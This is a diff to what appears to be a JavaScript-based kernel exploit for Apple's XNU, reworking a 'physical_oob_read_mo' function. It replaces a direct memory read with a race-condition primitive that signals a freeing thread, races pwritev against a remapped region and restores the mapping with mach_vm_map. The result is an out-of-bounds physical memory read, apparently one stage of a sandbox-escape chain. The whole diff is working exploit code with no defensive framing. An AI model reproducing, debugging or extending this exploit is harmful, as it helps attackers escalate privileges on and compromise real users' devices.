@@ -782,20 +782,42 @@
   function physical_oob_read_mo(mo, mo_offset, size, offset, buffer) {
     uwrite64(buffer, random_marker);
 
-    let src_addr = current_search_mapping_addr;
-    if (src_addr == 0n) {
-      return 1n;
-    }
-    let read_addr = src_addr + mo_offset + offset;
+    // Set up for free thread OVERWRITE
+    uwrite64(target_object_sync_ptr, mo);
+    uwrite64(target_object_offset_sync_ptr, mo_offset);
+    uwrite64(iov + 0x00n, pc_address + 0x3f00n);
+    uwrite64(iov + 0x08n, offset + size);
 
-    // Direct uread64 from search_mapping — simplest possible approach
-    let marker = uread64(read_addr);
-    uwrite64(_marker_surface + 0x3F28n, marker);  // DIAG: read value
-    uwrite64(_marker_surface + 0x3F30n, marker);  // DIAG: for sbx1 poll
+    // Signal free thread and immediately try pwritev (race window)
+    uwrite64(race_sync_ptr, 1n);
+    let w = pwritev(read_fd, iov, 1n, 0x3f00n);
+
+    // Wait for free thread to finish
+    cmp8_wait_for_change(race_sync_ptr, 1);
+
+    // Restore pc_address to original mapping
+    kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
+    if (kr != KERN_SUCCESS) {
+      LOG("[-] mach_vm_map restore failed!!!");
+      exit(0n);
+    }
+
+    // Read result — try pread from file, then direct read
+    let marker = 0n;
+    if (w == 0xFFFFFFFFFFFFFFFFn) {
+      let r = pread(read_fd, buffer, size, 0x3f00n + offset);
+      marker = uread64(buffer);
+    } else {
+      marker = uread64(pc_address + 0x3f00n + offset);
+    }
+
+    uwrite64(_marker_surface + 0x3F28n, marker);
+    uwrite64(_marker_surface + 0x3F30n, marker);
     uwrite64(buffer, marker);
 
+    uwrite64(target_object_sync_ptr, 0n);
+
     if (marker != random_marker && marker != 0n) {
-      uwrite64(_marker_surface + 0x3F18n, 0x444d523300000000n); // "DMR3" - success
       highiest_success_idx = 1n;
       return KERN_SUCCESS;
     }
